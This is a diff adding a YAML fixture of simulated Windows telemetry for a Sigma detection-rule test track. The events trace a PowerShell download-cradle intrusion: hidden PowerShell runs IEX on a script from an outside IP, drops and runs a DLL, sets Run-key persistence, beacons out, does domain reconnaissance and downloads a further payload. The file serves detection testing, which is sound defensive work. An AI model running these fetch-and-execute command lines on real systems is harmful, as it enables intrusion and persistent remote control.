@@ -1,0 +1,163 @@
+# Ataque atk-002: download cradle de PowerShell en servidor (spec B6 §5)
+#
+# 🔒 Dataset de la pista Sigma (B6). Lo lee el motor, no la consola.
+# Contra benign-servidor se miden los FP: los deploys diarios usan
+# powershell -File, no descargas.
+
+- id: ax-002-e01
+  ts: '2026-04-10T22:41:07Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5120
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5188
+    cmdline: powershell.exe -nop -w hidden -c (New-Object Net.WebClient).DownloadString('http://185.244.25.71/st.js')
+  integrity: Medium
+- id: ax-002-e02
+  ts: '2026-04-10T22:41:12Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5188
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5214
+    cmdline: powershell.exe -nop -c IEX (New-Object Net.WebClient).DownloadString('http://185.244.25.71/st.js')
+  integrity: Medium
+- id: ax-002-e03
+  ts: '2026-04-10T22:41:13Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5214
+  dst:
+    ip: 185.244.25.71
+    port: 80
+    hostname: cdn-updatejs.net
+  protocol: tcp
+  direction: outbound
+- id: ax-002-e04
+  ts: '2026-04-10T22:41:19Z'
+  type: file_create
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5214
+  file:
+    path: C:\ProgramData\Microsoft\Windows\Caches\svc_upd.dll
+    name: svc_upd.dll
+  hashes:
+    sha256: 9b3f7a10cd4e82b65f0a1c9d7e2b4583fa6c0d19e75b2c84d3f60a91b5e7c204
+- id: ax-002-e05
+  ts: '2026-04-10T22:41:26Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5214
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 5266
+    cmdline: rundll32.exe C:\ProgramData\Microsoft\Windows\Caches\svc_upd.dll,Start
+  integrity: Medium
+- id: ax-002-e06
+  ts: '2026-04-10T22:41:44Z'
+  type: registry_set
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 5266
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: WindowsSvcUpdate
+    data: C:\ProgramData\Microsoft\Windows\Caches\svc_upd.dll
+- id: ax-002-e07
+  ts: '2026-04-10T22:42:31Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\ProgramData\Microsoft\Windows\Caches\svc_upd.dll
+    pid: 5302
+  dst:
+    ip: 185.244.25.71
+    port: 443
+    hostname: cdn-updatejs.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 2048
+- id: ax-002-e08
+  ts: '2026-04-10T22:43:02Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\ProgramData\Microsoft\Windows\Caches\svc_upd.dll
+    pid: 5302
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5344
+    cmdline: cmd.exe /c whoami /all & systeminfo
+  integrity: Medium
+- id: ax-002-e09
+  ts: '2026-04-10T22:43:38Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5344
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 5371
+    cmdline: net.exe group "Domain Admins" /domain
+  integrity: Medium
+- id: ax-002-e10
+  ts: '2026-04-10T22:44:10Z'
+  type: network_connection
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5344
+  dst:
+    ip: 10.0.8.14
+    port: 445
+    hostname: SRV-DB-02
+  protocol: tcp
+  direction: outbound
+- id: ax-002-e11
+  ts: '2026-04-10T22:44:52Z'
+  type: file_create
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5344
+  file:
+    path: C:\Windows\Temp\collect.ps1
+    name: collect.ps1
+- id: ax-002-e12
+  ts: '2026-04-10T22:45:29Z'
+  type: process_creation
+  host: SRV-WEB-01
+  user: ACME\svc_web
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5344
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5402
+    cmdline: powershell.exe -nop -w hidden -c (New-Object Net.WebClient).DownloadFile('http://185.244.25.71/beacon.bin','C:\Windows\Temp\svc.log')
+  integrity: Medium
